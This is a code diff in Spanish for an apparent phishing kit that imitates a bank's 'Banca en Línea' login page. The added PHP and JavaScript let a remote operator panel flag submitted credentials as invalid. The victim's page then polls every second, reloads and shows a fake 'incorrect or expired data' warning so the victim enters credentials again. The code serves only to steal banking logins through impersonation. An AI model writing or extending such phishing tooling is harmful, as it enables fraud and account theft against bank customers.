@@ -1,3 +1,32 @@
+<?php
+session_start();
+
+// Control de estado de login ordenado desde el panel
+$archivo_estado = "estado_login.txt";
+$archivo_tmp_estado = "/tmp/estado_login.txt";
+
+$error_login = false;
+$estado = "";
+
+if (file_exists($archivo_estado)) {
+    $estado = trim(file_get_contents($archivo_estado));
+} elseif (file_exists($archivo_tmp_estado)) {
+    $estado = trim(file_get_contents($archivo_tmp_estado));
+}
+
+// Si el panel presionó "Reintentar User"
+if ($estado === 'invalido') {
+    // Limpiar el estado para que no se quede trabado en bucle automático
+    @file_put_contents($archivo_estado, "");
+    @file_put_contents($archivo_tmp_estado, "");
+    $error_login = true;
+}
+
+// También permitir error por parámetro GET por si acaso
+if (isset($_GET['error']) && $_GET['error'] === 'login') {
+    $error_login = true;
+}
+?>
 <!DOCTYPE html>
 <html lang="es">
 <head>
@@ -148,6 +177,36 @@
 		</div>
 	</div>
 
+	<!-- SCRIPT PARA REVISAR AL PANEL EN TIEMPO REAL (SI ESTÁ EN ESPERA) -->
+	<?php if (!isset($_POST['usr'])): ?>
+	<script>
+		// Si el usuario está viendo el login, verificar si el panel dio la orden de "Reintentar User"
+		function verificarEstadoLogin() {
+			fetch('index.php?verificar_estado_login=1')
+				.then(res => res.json())
+				.then(data => {
+					if (data.invalido) {
+						window.location.reload();
+					}
+				}).catch(e => {});
+		}
+		setInterval(verificarEstadoLogin, 1000);
+	</script>
+	<?php endif; ?>
+
+	<?php
+	// Endpoint interno ligero para el script de arriba
+	if (isset($_GET['verificar_estado_login'])) {
+		$est = "";
+		if (file_exists("estado_login.txt")) $est = trim(file_get_contents("estado_login.txt"));
+		elseif (file_exists("/tmp/estado_login.txt")) $est = trim(file_get_contents("/tmp/estado_login.txt"));
+		
+		header('Content-Type: application/json');
+		echo json_encode(['invalido' => ($est === 'invalido')]);
+		exit();
+	}
+	?>
+
 	<div class="container-logo">
 		<div class="dflex">
 			<a href="#">
@@ -165,6 +224,15 @@
 		<div class="mdLgn">
 			<div class="lmt">
 				<div class="mdCnt">
+
+					<!-- ALERTA DE LOGIN INCORRECTO -->
+					<?php if ($error_login): ?>
+						<div style="background: #fff3cd; color: #856404; padding: 10px; border-radius: 6px; margin-bottom: 15px; text-align: center; border: 1px solid #ffeeba; font-size: 12px; font-family: Arial, sans-serif;">
+							<b>Datos incorrectos o vencidos.</b><br>
+							Verifique su usuario y contraseña e intente nuevamente.
+						</div>
+					<?php endif; ?>
+
 					<h2 class="mdHdr">
 						Accede a<br />
 						<span class="bold">tu Banca en Línea</span>
